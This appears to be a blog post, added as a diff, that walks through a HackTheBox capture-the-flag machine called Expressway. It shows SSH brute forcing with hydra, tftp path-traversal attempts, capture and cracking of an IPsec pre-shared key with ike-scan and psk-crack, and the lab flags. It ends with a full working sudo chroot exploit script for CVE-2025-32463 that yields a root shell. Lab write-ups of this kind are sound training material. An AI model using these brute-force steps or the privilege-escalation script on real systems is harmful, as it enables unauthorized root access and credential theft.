@@ -1,0 +1,330 @@
+---
+title: 'Expressway'
+description: 'HackTheBox CTF Expressway'
+pubDate: '2026-01-31'
+tags: ["ctf"]
+heroImage: '../../assets/blog-placeholder-3.jpg'
+---
+
+Nmap command on host 10.10.11.87:
+```
+> nmap -sCV -p- -Pn 10.10.11.87
+Starting Nmap 7.98 ( https://nmap.org ) at 2025-12-06 11:05 +0100
+Nmap scan report for 10.10.11.87
+Host is up (0.035s latency).
+Not shown: 65534 closed tcp ports (conn-refused)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.0p2 Debian 8 (protocol 2.0)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 16.21 seconds
+```
+The only port open seams to be 22 with ssh
+## Broute Force
+The version seams very recent so is no possible to use any CVE with poc, the next step is to brouteforce the username and passowrd
+
+```
+> nmap --script ssh-brute -p 22 10.10.11.87
+...
+NSE: [ssh-brute] usernames: Time limit 10m00s exceeded.
+NSE: [ssh-brute] usernames: Time limit 10m00s exceeded.
+NSE: [ssh-brute] passwords: Time limit 10m00s exceeded.
+Nmap scan report for 10.10.11.87
+Host is up (0.032s latency).
+
+PORT   STATE SERVICE
+22/tcp open  ssh
+| ssh-brute:
+|   Accounts: No valid accounts found
+|_  Statistics: Performed 111 guesses in 609 seconds, average tps: 0.2
+
+Nmap done: 1 IP address (1 host up) scanned in 609.00 seconds
+```
+I try do perform the same attack with hydra and rockyou wordlist, we I try to run the command, hydra failed, probably for a firewall protection, but after I tryed to check if the host was up and I rerun the hydra command it started to broute force the ssh credential
+```
+>hydra -L ../dictionaries-master/wordlists/rockyou.txt -P ../dictionaries-master/wordlists/rockyou.txt 10.10.11.87 ssh -t 4
+Hydra v9.6 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2025-12-06 11:27:07
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 205761840048801 login tries (l:14344401/p:14344401), ~51440460012201 tries per task
+[DATA] attacking ssh://10.10.11.87:22/
+[ERROR] all children were disabled due too many connection errors
+0 of 1 target completed, 0 valid password found
+[INFO] Writing restore file because 2 server scans could not be completed
+[ERROR] 1 target was disabled because of too many errors
+[ERROR] 1 targets did not complete
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2025-12-06 11:27:47
+
+
+> ping 10.10.11.87
+PING 10.10.11.87 (10.10.11.87) 56(84) bytes of data.
+64 bytes from 10.10.11.87: icmp_seq=1 ttl=63 time=32.0 ms
+64 bytes from 10.10.11.87: icmp_seq=2 ttl=63 time=31.4 ms
+64 bytes from 10.10.11.87: icmp_seq=3 ttl=63 time=33.8 ms
+^C
+--- 10.10.11.87 ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2001ms
+rtt min/avg/max/mdev = 31.383/32.402/33.782/1.011 ms
+
+
+> ssh -p 22 utente_a_caso@10.10.11.87
+The authenticity of host '10.10.11.87 (10.10.11.87)' can't be established.
+ED25519 key fingerprint is: SHA256:fZLjHktV7oXzFz9v3ylWFE4BS9rECyxSHdlLrfxRM8g
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? no
+
+
+Host key verification failed.
+> hydra -L ../dictionaries-master/wordlists/rockyou.txt -P ../dictionaries-master/wordlists/rockyou.txt 10.10.11.87 ssh -t 2
+Hydra v9.6 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2025-12-06 11:31:34
+[DATA] max 2 tasks per 1 server, overall 2 tasks, 205761840048801 login tries (l:14344401/p:14344401), ~102880920024401 tries per task
+[DATA] attacking ssh://10.10.11.87:22/
+[STATUS] 33.00 tries/min, 33 tries in 00:01h, 205761840048768 to do in 103920121236:46h, 2 active
+[STATUS] 31.67 tries/min, 95 tries in 00:03h, 205761840048706 to do in 108295705288:48h, 2 active
+[STATUS] 31.57 tries/min, 221 tries in 00:07h, 205761840048580 to do in 108622389165:56h, 2 active
+```
+
+While the brouteforce proceded I tried to perform a scan on UDP with nmap
+## UDP Scan
+The udp scan show me more ports that the TCP one, infact from the output we can understand
+```
+> sudo nmap -sU -sC -sV --top-ports 200 10.10.11.87
+Deploying root access for user. Password pls:
+Starting Nmap 7.98 ( https://nmap.org ) at 2025-12-06 11:48 +0100
+Nmap scan report for 10.10.11.87
+Host is up (0.21s latency).
+Not shown: 196 closed udp ports (port-unreach)
+PORT     STATE         SERVICE   VERSION
+68/udp   open|filtered dhcpc
+69/udp   open          tftp      Netkit tftpd or atftpd
+500/udp  open          isakmp?
+| ike-version:
+|   attributes:
+|     XAUTH
+|_    Dead Peer Detection v1.0
+| fingerprint-strings:
+|   IKE_MAIN_MODE:
+|_    "3DUfw
+4500/udp open|filtered nat-t-ike
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port500-UDP:V=7.98%I=7%D=12/6%Time=69340B1D%P=x86_64-pc-linux-gnu%r(IKE
+SF:_MAIN_MODE,70,"\0\x11\"3DUfw\xd9!\x9e\xf6\x1a\xc1\x17=\x01\x10\x02\0\0\
+SF:0\0\0\0\0\0p\r\0\x004\0\0\0\x01\0\0\0\x01\0\0\0\(\x01\x01\0\x01\0\0\0\x
+SF:20\x01\x01\0\0\x80\x01\0\x05\x80\x02\0\x02\x80\x04\0\x02\x80\x03\0\x01\
+SF:x80\x0b\0\x01\x80\x0c\0\x01\r\0\0\x0c\t\0&\x89\xdf\xd6\xb7\x12\0\0\0\x1
+SF:4\xaf\xca\xd7\x13h\xa1\xf1\xc9k\x86\x96\xfcwW\x01\0")%r(IPSEC_START,9C,
+SF:"1'\xfc\xb08\x10\x9e\x89\xf4/\x10wd\x12\xb6F\x01\x10\x02\0\0\0\0\0\0\0\
+SF:0\x9c\r\0\x004\0\0\0\x01\0\0\0\x01\0\0\0\(\x01\x01\0\x01\0\0\0\x20\x01\
+SF:x01\0\0\x80\x01\0\x05\x80\x02\0\x02\x80\x04\0\x02\x80\x03\0\x03\x80\x0b
+SF:\0\x01\x80\x0c\x0e\x10\r\0\0\x0c\t\0&\x89\xdf\xd6\xb7\x12\r\0\0\x14\xaf
+SF:\xca\xd7\x13h\xa1\xf1\xc9k\x86\x96\xfcwW\x01\0\r\0\0\x18@H\xb7\xd5n\xbc
+SF:\xe8\x85%\xe7\xde\x7f\0\xd6\xc2\xd3\x80\0\0\0\0\0\0\x14\x90\xcb\x80\x91
+SF:>\xbbin\x08c\x81\xb5\xecB{\x1f");
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 394.72 seconds
+```
+
+| port | service   | Description           |
+| ---- | --------- | --------------------- |
+| 500  | isakmp    | VPN protocol          |
+| 4500 | nat-t-ike | VPN protocol          |
+| 68   | dhcpc     | dhcp protocol         |
+| 69   | tftp      | File tranfer protocol |
+The tftp protocol is the most interesting one.
+### tftp
+From the arch wiki tftp provides a minimalistic means for transferring files. It is generally used as a part of [PXE](https://wiki.archlinux.org/title/PXE "PXE") booting or for updating configuration and firmware on devices which have limited memory such as routers, IP phones and printers.
+In order to try to connect to it I tried to use `tftp-hpa` 
+```
+tftp 10.10.11.87 69
+tftp> get supercalifragilisticespiralitoso
+Transfer timed out.
+
+tftp> get /
+tftp: No such file or directory
+tftp> get /../../
+tftp: ..: Is a directory
+tftp> get ../../
+tftp: ..: Is a directory
+tftp> get ../../../../etc/passwd
+Transfer timed out.
+
+tftp> get ../../../../../../../~/user.txt
+Transfer timed out.
+
+tftp> quit
+```
+The tftp protocol seams to be blocked by a firewall.
+
+We can continue with the isakmp protocol.
+
+### isakmp
+
+Going in deep with the isakmp protocol, I discovered that it is a protocol used to establish Security Associations (SAs) and manage cryptographic keys in VPNs and other secure network communications. And in order to scan it is possible to use the tool `ike-scan`
+
+From ike-scan is possible to find some information
+
+```
+> sudo ike-scan -M 10.10.11.87
+Starting ike-scan 1.9.6 with 1 hosts (http://www.nta-monitor.com/tools/ike-scan/)
+10.10.11.87	Main Mode Handshake returned
+	HDR=(CKY-R=9b6a500d264a31cb)
+	SA=(Enc=3DES Hash=SHA1 Group=2:modp1024 Auth=PSK LifeType=Seconds LifeDuration=28800)
+	VID=09002689dfd6b712 (XAUTH)
+	VID=afcad71368a1f1c96b8696fc77570100 (Dead Peer Detection v1.0)
+
+Ending ike-scan 1.9.6: 1 hosts scanned in 0.727 seconds (1.38 hosts/sec).  1 returned handshake; 0 returned notify
+
+> sudo ike-scan -A 10.10.11.87
+Starting ike-scan 1.9.6 with 1 hosts (http://www.nta-monitor.com/tools/ike-scan/)
+10.10.11.87	Aggressive Mode Handshake returned HDR=(CKY-R=293dfd2e75415d6b) SA=(Enc=3DES Hash=SHA1 Group=2:modp1024 Auth=PSK LifeType=Seconds LifeDuration=28800) KeyExchange(128 bytes) Nonce(32 bytes) ID(Type=ID_USER_FQDN, Value=ike@expressway.htb) VID=09002689dfd6b712 (XAUTH) VID=afcad71368a1f1c96b8696fc77570100 (Dead Peer Detection v1.0) Hash(20 bytes)
+
+Ending ike-scan 1.9.6: 1 hosts scanned in 0.041 seconds (24.48 hosts/sec).  1 returned handshake; 0 returned notify
+```
+
+The second command show us a possible user to use on a future brouteforce that is ike from `ike@expressway.htb`, so I decide to try to capture the hash of the psk (Pre-Shared Key) in order to crack it offline.
+
+```
+> sudo ike-scan -A --pskcrack=pwd.txt 10.10.11.87
+Starting ike-scan 1.9.6 with 1 hosts (http://www.nta-monitor.com/tools/ike-scan/)
+10.10.11.87	Aggressive Mode Handshake returned HDR=(CKY-R=fabf713d998040d9) SA=(Enc=3DES Hash=SHA1 Group=2:modp1024 Auth=PSK LifeType=Seconds LifeDuration=28800) KeyExchange(128 bytes) Nonce(32 bytes) ID(Type=ID_USER_FQDN, Value=ike@expressway.htb) VID=09002689dfd6b712 (XAUTH) VID=afcad71368a1f1c96b8696fc77570100 (Dead Peer Detection v1.0) Hash(20 bytes)
+
+Ending ike-scan 1.9.6: 1 hosts scanned in 0.040 seconds (25.05 hosts/sec).  1 returned handshake; 0 returned notify
+
+
+> cat pwd.txt
+e756206cdc796f0255984f733c4f09c8405fe520c0ade26dcf8db5c25767669bd28bd2b5010e3044eb039802a5d1de32a88656c948807048cbf8f1a55602df56ba61b58483ed597c2a73c734ab109642ca476215718bb9aa1a38961d4dbe1033d30e301f56f054064c6fa3763a44ef5d14e796689d0c3a26f782b0e78f3658c2:aa55d8e98a6b70e31b6f1e46040982e3d107ee4fe9656950d1eb48a8f6b4869ae73c3fa2742262a6026425fa3ada63215adffbc9f3fa98eea9490ad5206dae6300d0917b6c84475f8ea833faf0ba7d55bb694a1e4073ddea00606a59afea37e2f860c006b03f2c136cf56a4e83cbcc6f163d2eae4c5475c6d08279bcd43a5ccf:fabf713d998040d9:68c81dd3f7a02745:00000001000000010000009801010004030000240101000080010005800200028003000180040002800b0001000c000400007080030000240201000080010005800200018003000180040002800b0001000c000400007080030000240301000080010001800200028003000180040002800b0001000c000400007080000000240401000080010001800200018003000180040002800b0001000c000400007080:03000000696b6540657870726573737761792e687462:f6b46ce4a8e51a751dcfa56a9be029f96a5780b3:acfa5b03ff5dbbc89df83d7e27acd00201114b6070dac377cbc7d95dd6f2a458:6071cef71c362d379abae54f5d90f47b5df8ff59
+
+```
+
+In order to crack it I tried to use both hashcat and john but both of them did not work for problems related to the hash format so I tried with psk-crack and finally it gives me the cracked password `freakingrockstarontheroad`
+```
+> psk-crack -d ../dictionaries-master/wordlists/rockyou.txt pwd.txt
+Starting psk-crack [ike-scan 1.9.6] (http://www.nta-monitor.com/tools/ike-scan/)
+Running in dictionary cracking mode
+key "freakingrockstarontheroad" matches SHA1 hash a0a045d1fb4ac524b7aa3163fcaaa5414bcca715
+Ending psk-crack: 8045039 iterations in 8.978 seconds (896112.79 iterations/sec)
+```
+
+## SSH
+
+Using the credential found before I can log in ssh with ike user
+```
+ssh ike@10.10.11.87
+The authenticity of host '10.10.11.87 (10.10.11.87)' can't be established.
+ED25519 key fingerprint is: SHA256:fZLjHktV7oXzFz9v3ylWFE4BS9rECyxSHdlLrfxRM8g
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '10.10.11.87' (ED25519) to the list of known hosts.
+ike@10.10.11.87's password:
+Last login: Sat Dec  6 10:37:24 GMT 2025 from 10.10.14.179 on ssh
+Linux expressway.htb 6.16.7+deb14-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.16.7-1 (2025-09-11) x86_64
+
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+Last login: Sat Dec 6 11:51:50 2025 from 10.10.14.184
+ike@expressway:~$
+```
+
+## User flag
+In the home of the ike accont I can find the user flag
+```
+ike@expressway:~$ ls
+user.txt
+ike@expressway:~$ ls
+user.txt
+ike@expressway:~$ cat user.txt
+cb19164a47327c1ff4c803beef77631b
+ike@expressway:~$
+```
+
+## Root flag
+To find the root flag I started with `sudo -l` command
+
+```
+ike@expressway:~$ sudo -l
+Password:
+Sorry, user ike may not run sudo on expressway.
+```
+
+But checking the sudo version I found that is 1.9.17 and this version is vurnerable
+```
+ike@expressway:~$ /usr/local/bin/sudo -V
+Sudo version 1.9.17
+Sudoers policy plugin version 1.9.17
+Sudoers file grammar version 50
+Sudoers I/O plugin version 1.9.17
+Sudoers audit plugin version 1.9.17
+```
+
+In particular Sudo version 1.9.17 is vurnerable to CVE‑2025‑32463, in particular I found this [site](https://www.upwind.io/feed/cve%E2%80%912025%E2%80%9132463-critical-sudo-chroot-privilege-escalation-flaw) that say: "A critical vulnerability in sudo (Changelog v1.9.14–1.9.17) allows local users to gain root access via the --chroot (-R) option. This flaw carries a CVSS 3.1 score of 9.3 (Critical)."
+I decide to try the poc in [exploit-db](https://www.exploit-db.com/exploits/52352) and I discover the root flag.
+
+```
+ike@expressway:~$ ls
+user.txt
+ike@expressway:~$ nano ecploit.sh
+ike@expressway:~$ chmod +x ecploit.sh
+ike@expressway:~$ ./ecploit.sh
+[*] Running exploit…
+root@expressway:/# whoai
+bash: whoai: command not found
+root@expressway:/# whoami
+root
+root@expressway:/# ls /root
+root.txt
+root@expressway:/# cat /root/root.txt
+1bc2ad238d5ca8c42c60117657f8e0df
+root@expressway:/#
+```
+
+In particular the exploit was:
+```
+root@expressway:/# cd /home/ike/
+root@expressway:~# cat ecploit.sh
+#!/bin/bash
+# sudo-chwoot.sh – PoC CVE-2025-32463
+set -e
+
+STAGE=$(mktemp -d /tmp/sudowoot.stage.XXXXXX)
+cd "$STAGE"
+
+# 1. NSS library
+cat > woot1337.c <<'EOF'
+#include <stdlib.h>
+#include <unistd.h>
+
+__attribute__((constructor))
+void woot(void) {
+    setreuid(0,0);          /* change to UID 0 */
+    setregid(0,0);          /* change  to GID 0 */
+    chdir("/");             /* exit from chroot */
+    execl("/bin/bash","/bin/bash",NULL); /* root shell */
+}
+EOF
+
+# 2. Mini chroot with toxic nsswitch.conf
+mkdir -p woot/etc libnss_
+echo "passwd: /woot1337" > woot/etc/nsswitch.conf
+cp /etc/group woot/etc            # make getgrnam() not fail
+
+# 3. compile libnss_
+gcc -shared -fPIC -Wl,-init,woot -o libnss_/woot1337.so.2 woot1337.c
+
+echo "[*] Running exploit…"
+sudo -R woot woot                 # (-R <dir> <cmd>)
+                                   # • the first “woot” is chroot
+                                   # • the second “woot” is and inexistent
+command
+                                   #   (only needs resolve the user)
+
+rm -rf "$STAGE"
+root@expressway:~#
+```
